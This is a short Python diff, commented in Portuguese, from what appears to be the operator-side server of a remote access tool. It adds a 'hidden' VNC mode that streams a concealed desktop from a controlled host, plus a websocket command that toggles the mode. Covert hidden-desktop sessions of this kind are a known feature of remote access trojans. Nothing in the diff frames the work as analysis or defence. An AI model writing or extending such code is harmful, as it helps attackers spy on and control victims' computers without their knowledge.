@@ -20,15 +20,22 @@ _vnc: dict[int, dict] = {}
 VNC_TTL = 600  # 10 min
 
 
-def vnc_request(host_id: int) -> bool:
-    """Operador pede VNC. O listener ativa o modo na próxima conexão."""
+def vnc_request(host_id: int, hidden: bool = False) -> bool:
+    """Operador pede VNC. O listener ativa o modo na próxima conexão.
+    hidden=True: captura o desktop oculto (STREAM|hidden)."""
     _vnc[host_id] = {
         "requested_until": time.time() + VNC_TTL,
         "frames": asyncio.Queue(),
         "input": asyncio.Queue(),
         "active": False,
+        "hidden": hidden,
     }
     return True
+
+
+def vnc_hidden(host_id: int) -> bool:
+    v = _vnc.get(host_id)
+    return bool(v and v.get("hidden"))
 
 
 def vnc_stop(host_id: int) -> None:
@@ -110,6 +117,12 @@ def register_vnc_routes(app: FastAPI) -> None:
                     if "text" in raw:
                         msg = json.loads(raw["text"])
                         t = msg.get("t")
+                        if t == "mode":
+                            v = _vnc.get(host_id)
+                            if v:
+                                v["hidden"] = bool(msg.get("hidden"))
+                                v["active"] = False   # listener re-manda STREAM
+                            continue
                         if t == "m":
                             import struct
                             x, y = int(msg.get("x", 0)), int(msg.get("y", 0))
